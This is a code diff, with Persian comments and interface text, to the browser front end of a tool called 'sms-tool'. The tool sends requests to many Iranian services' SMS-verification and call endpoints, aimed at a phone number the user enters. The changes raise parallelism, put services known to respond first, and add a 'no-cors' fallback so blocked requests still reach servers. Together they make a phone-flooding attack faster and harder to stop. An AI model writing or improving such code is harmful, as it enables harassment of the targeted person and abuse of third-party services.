@@ -35,7 +35,7 @@
   .status b { color: #3fb950; }
   .status .bad { color: #f85149; }
   #log {
-    margin-top: 12px; height: 220px; overflow: auto; padding: 10px; border-radius: 9px;
+    margin-top: 12px; height: 200px; overflow: auto; padding: 10px; border-radius: 9px;
     background: #010409; border: 1px solid #21262d;
     font: 12px/1.6 ui-monospace, SFMono-Regular, Menlo, monospace; direction: ltr; text-align: left;
     white-space: pre-wrap; color: #8b949e;
@@ -57,7 +57,8 @@
 <div class="hint">
   توکن از <a href="https://github.com/settings/tokens?type=beta" target="_blank" rel="noopener">settings/tokens</a>
   با دسترسی <b>Actions: Read and write</b> روی همین ریپو بساز. توکن فقط در مرورگر خودت ذخیره می‌شود.
-  بدون توکن، درخواست‌ها از خود مرورگر می‌روند (بعضی سرویس‌ها CORS دارند و رد می‌شوند).
+  بدون توکن، درخواست‌ها از خود مرورگر می‌روند: سرویس‌هایی که CORS ندارند جوابشان خوانده نمی‌شود
+  ولی درخواست می‌رود، و مرورگر اجازه‌ی تغییر User-Agent را نمی‌دهد.
 </div>
 
 <div class="row">
@@ -87,6 +88,18 @@
 
 <script>
 const OWNER = 'MrTelo', REPO = 'sms-tool', WF = 'runner.yml', BRANCH = 'main';
+const CONCURRENCY = 16;
+const REQ_TIMEOUT = 6000;
+const MAX_FAILS = 3;
+const COOLDOWN_MS = 60000;
+
+/* سرویس‌هایی که در اجرای سروری جواب داده‌اند — اول اینها زده می‌شوند */
+const WORKING = new Set(['3tex','80w','account724','achareh','adinehbook','alibaba','alopeyk_safir',
+  'badparak','bartarinha','behtarino','chechilas','daal','dalfak','dastaneman','drsaina','gap','gapfilm',
+  'ghabzino','hiword','hovalvakil','iranamlaak','jabama','janebi','kilid','lendo','mahouney','manoshahr',
+  'maxbax','mobit','mobogift','queenaccessories','rubika','shahrfarsh','shimashoes','sibbank','simkhan',
+  'snapp_digital','steelalborz','sunnybook','tagmond','tap30','tapsi_drivers','tikban','torob','ubike',
+  'vinaaccessory','zoodex']);
 
 const $ = (s) => document.querySelector(s);
 const logBox = $('#log');
@@ -94,6 +107,8 @@ const statusBox = $('#status');
 
 let runId = null, pollTimer = null, clientRunning = false;
 let stats = { sent: 0, ok: 0, bad: 0, opaque: 0 };
+let fails = new Map();
+let startedAt = 0;
 
 if (localStorage.getItem('gh_token')) $('#token').value = localStorage.getItem('gh_token');
 if (localStorage.getItem('target')) $('#phone').value = localStorage.getItem('target');
@@ -104,6 +119,7 @@ function log(msg) {
   const t = new Date().toTimeString().slice(0, 8);
   logBox.textContent += `[${t}] ${msg}\n`;
   logBox.scrollTop = logBox.scrollHeight;
+  if (logBox.textContent.length > 8000) logBox.textContent = logBox.textContent.slice(-6000);
 }
 
 function say(html) { statusBox.innerHTML = html; }
@@ -143,8 +159,6 @@ async function latestRun() {
 }
 
 /* ---------- تمپلیت ---------- */
-const TOKENS = ['cc', 'intl', 'local'];
-
 function renderStr(s, sp, ua) {
   return String(s)
     .replaceAll('{cc}', sp.cc)
@@ -181,7 +195,7 @@ function buildRequest(api, sp) {
   }, renderDeep(api.headers || {}, sp, ua));
 
   let body;
-  let method = (api.method || 'POST').toUpperCase();
+  const method = (api.method || 'POST').toUpperCase();
 
   if (api.payload !== undefined) {
     headers['Content-Type'] = 'application/json';
@@ -193,50 +207,103 @@ function buildRequest(api, sp) {
   } else if (api.params !== undefined) {
     const q = new URLSearchParams(renderDeep(api.params, sp, ua)).toString();
     url += (url.includes('?') ? '&' : '?') + q;
-  } else {
-    body = undefined;
   }
 
   return { url, method, headers, body };
 }
 
-/* ---------- حالت مرورگری (بدون توکن) ---------- */
+const SAFELISTED = ['application/x-www-form-urlencoded', 'multipart/form-data', 'text/plain'];
+
+async function timed(promise, ms) {
+  let timer;
+  const t = new Promise((_, rej) => { timer = setTimeout(() => rej(new Error('timeout')), ms); });
+  try { return await Promise.race([promise, t]); } finally { clearTimeout(timer); }
+}
+
+async function fire(api, sp) {
+  const req = buildRequest(api, sp);
+  try {
+    const r = await timed(fetch(req.url, {
+      method: req.method, headers: req.headers, body: req.body,
+      mode: 'cors', credentials: 'omit', cache: 'no-store'
+    }), REQ_TIMEOUT);
+    if (r.ok) return { ok: true, kind: 'cors', status: r.status };
+    return { ok: false, kind: 'cors', status: r.status };
+  } catch (e) {
+    // CORS یا پری‌فلایت رد شد: درخواست را با no-cors بفرست تا حداقل برسد
+    const h = {};
+    const ct = (req.headers['Content-Type'] || '').split(';')[0].trim();
+    if (SAFELISTED.includes(ct)) h['Content-Type'] = ct;
+    try {
+      await timed(fetch(req.url, { method: req.method, headers: h, body: req.body, mode: 'no-cors' }), REQ_TIMEOUT);
+      return { ok: true, kind: 'opaque', status: 0 };
+    } catch (_) {
+      return { ok: false, kind: 'dead', status: 0 };
+    }
+  }
+}
+
+/* ---------- حالت مرورگری ---------- */
 async function clientLoop(sp) {
   const apis = (await (await fetch('apis.json')).json()).filter(a => a.url && a.enabled !== false);
   const mode = $('#mode').value;
   const list = apis.filter(a => {
     const isCall = (a.tags || []).some(t => String(t).toLowerCase() === 'call');
     return mode === 'both' || (mode === 'call') === isCall;
+  }).map(a => {
+    a._k = String(a.name || '').toLowerCase().replace(/[^a-z0-9]+/g, '_').replace(/^_|_$/g, '');
+    return a;
   });
-  log(`حالت مرورگری: ${list.length} سرویس، بدون توکن. توجه: مرورگر اجازه تغییر User-Agent را نمی‌دهد.`);
+
+  const priority = list.filter(a => WORKING.has(a._k));
+  const rest = list.filter(a => !WORKING.has(a._k));
+  log(`حالت مرورگری: ${list.length} سرویس (${priority.length} تای شناخته‌شده اول). هم‌زمانی ${CONCURRENCY}.`);
 
   while (clientRunning) {
-    const order = list.slice().sort(() => Math.random() - 0.5);
-    for (const api of order) {
-      if (!clientRunning) break;
-      const req = buildRequest(api, sp);
+    const now = Date.now();
+    const live = [...priority, ...rest].filter(a => {
+      const f = fails.get(a._k);
+      return !f || f.n < MAX_FAILS || f.until < now;
+    }).sort(() => Math.random() - 0.5);
+
+    await pool(live, CONCURRENCY, async (api) => {
+      if (!clientRunning) return;
       stats.sent++;
-      try {
-        const ctrl = new AbortController();
-        const t = setTimeout(() => ctrl.abort(), 9000);
-        const r = await fetch(req.url, { method: req.method, headers: req.headers, body: req.body, signal: ctrl.signal });
-        clearTimeout(t);
-        if (r.ok) stats.ok++; else stats.bad++;
-      } catch (e) {
+      const r = await fire(api, sp);
+      if (r.ok) {
+        if (r.kind === 'opaque') stats.opaque++; else stats.ok++;
+        fails.set(api._k, { n: 0, until: 0 });
+      } else {
         stats.bad++;
-        try {
-          await fetch(req.url, { method: req.method, body: req.body, mode: 'no-cors' });
-          stats.opaque++;
-        } catch (_) {}
+        const f = fails.get(api._k) || { n: 0, until: 0 };
+        f.n++;
+        if (f.n >= MAX_FAILS) f.until = Date.now() + COOLDOWN_MS;
+        fails.set(api._k, f);
       }
       renderStats();
-      await new Promise(r => setTimeout(r, 120));
-    }
+    });
+
+    if (clientRunning) await sleep(400);
   }
 }
 
+async function pool(items, limit, worker) {
+  let i = 0;
+  const runners = Array.from({ length: Math.min(limit, items.length) }, async () => {
+    while (clientRunning && i < items.length) {
+      const item = items[i++];
+      await worker(item);
+    }
+  });
+  await Promise.all(runners);
+}
+
+const sleep = (ms) => new Promise(r => setTimeout(r, ms));
+
 function renderStats() {
-  say(`ارسال: <b>${stats.sent}</b> · موفق: <b>${stats.ok}</b> · ناموفق: <span class="bad">${stats.bad}</span> · خاموش: ${stats.opaque}`);
+  const secs = Math.max(1, (Date.now() - startedAt) / 1000);
+  const rate = (stats.sent / secs).toFixed(1);
+  say(`ارسال: <b>${stats.sent}</b> · موفق: <b>${stats.ok}</b> · بی‌جواب(ارسال‌شده): ${stats.opaque} · ناموفق: <span class="bad">${stats.bad}</span> · سرعت: ${rate}/s`);
 }
 
 /* ---------- شروع / توقف ---------- */
@@ -248,13 +315,15 @@ $('#start').addEventListener('click', async () => {
   $('#stop').disabled = false;
   logBox.textContent = '';
   stats = { sent: 0, ok: 0, bad: 0, opaque: 0 };
+  fails = new Map();
+  startedAt = Date.now();
 
   const token = $('#token').value.trim();
 
   if (!token) {
     clientRunning = true;
     say('در حال ارسال از مرورگر…');
-    clientLoop(sp).catch(e => { log('خطا: ' + e.message); });
+    clientLoop(sp).catch(e => { log('خطا: ' + e.message); say('<span class="bad">' + e.message + '</span>'); });
     return;
   }
 
